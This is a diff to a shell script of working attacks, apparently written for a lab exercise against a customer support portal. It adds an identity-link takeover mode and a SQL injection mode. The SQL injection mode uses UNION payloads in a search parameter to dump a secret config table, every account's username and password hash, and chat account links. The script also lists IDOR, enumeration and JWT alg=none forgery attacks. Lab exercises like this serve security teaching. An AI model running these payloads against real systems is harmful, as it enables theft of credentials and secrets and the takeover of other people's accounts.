@@ -6,6 +6,8 @@
 #   Attack 5  Enumeration (id oracle)                  ./portal_attacks.sh enum [max_id]
 #   Attack 6  Overwrite / destruction (IDOR write)     ./portal_attacks.sh edit <ticket_id> "<new body>"
 #   Attack 8  OAuth / token misuse (JWT alg=none)      ./portal_attacks.sh escalate
+#   misc 9    Identity link takeover (login mismatch)  ./portal_attacks.sh hijack <chat_external_user_id>
+#   misc 10   Database exfiltration (SQL injection)    ./portal_attacks.sh exfil
 #
 # You authenticate as an ORDINARY customer (e.g. alice) - the bugs let that
 # account reach other customers' tickets. Credentials come from the lab login
@@ -84,6 +86,35 @@ PY
     curl -fsS -b "$JAR" "$TARGET/support/api/admin/flag" \
          -H "Authorization: Bearer $forged" | python3 -m json.tool
     ;;
+  hijack)                                 # ---- misc 9: identity link takeover ----
+    ext="${2:?usage: hijack <chat_external_user_id>  (get it from exfil of account_links)}"
+    login; tok="$(csrf)"
+    echo "# POST /support/api/assistant/link  (binds a chat identity to us, no ownership check)"
+    echo "# we are '$G07_USER'; relinking chat user '$ext' to our customer id:"
+    curl -fsS -b "$JAR" -X POST "$TARGET/support/api/assistant/link" \
+         -H 'Content-Type: application/json' -H "X-CSRF-Token: $tok" \
+         --data "{\"external_user_id\":$(jstr "$ext")}" | python3 -m json.tool
+    ;;
+  exfil)                                  # ---- misc 10: SQL injection DB dump ----
+    login
+    echo "# GET /support/api/tickets/search?q=...  (q is concatenated into SQL)"
+    echo
+    echo "## dump the server config table (holds a secret the API never exposes):"
+    curl -fsS -b "$JAR" -G "$TARGET/support/api/tickets/search" \
+         --data-urlencode "q=' UNION SELECT 1, name, value FROM config -- " \
+      | python3 -m json.tool
+    echo
+    echo "## dump every account's username + password hash:"
+    curl -fsS -b "$JAR" -G "$TARGET/support/api/tickets/search" \
+         --data-urlencode "q=' UNION SELECT customer_id, username, password_hash FROM customer_accounts -- " \
+      | python3 -m json.tool
+    echo
+    echo "## dump the chat account links (external_user_id -> customer) for the hijack attack:"
+    curl -fsS -b "$JAR" -G "$TARGET/support/api/tickets/search" \
+         --data-urlencode "q=' UNION SELECT customer_id, provider, external_user_id FROM account_links -- " \
+      | python3 -m json.tool
+    ;;
   *)
-    echo "usage: $0 {read <id> | enum [max] | edit <id> <body> | escalate}" >&2; exit 2 ;;
+    echo "usage: $0 {read <id> | enum [max] | edit <id> <body> | escalate | hijack <ext_id> | exfil}" >&2
+    exit 2 ;;
 esac
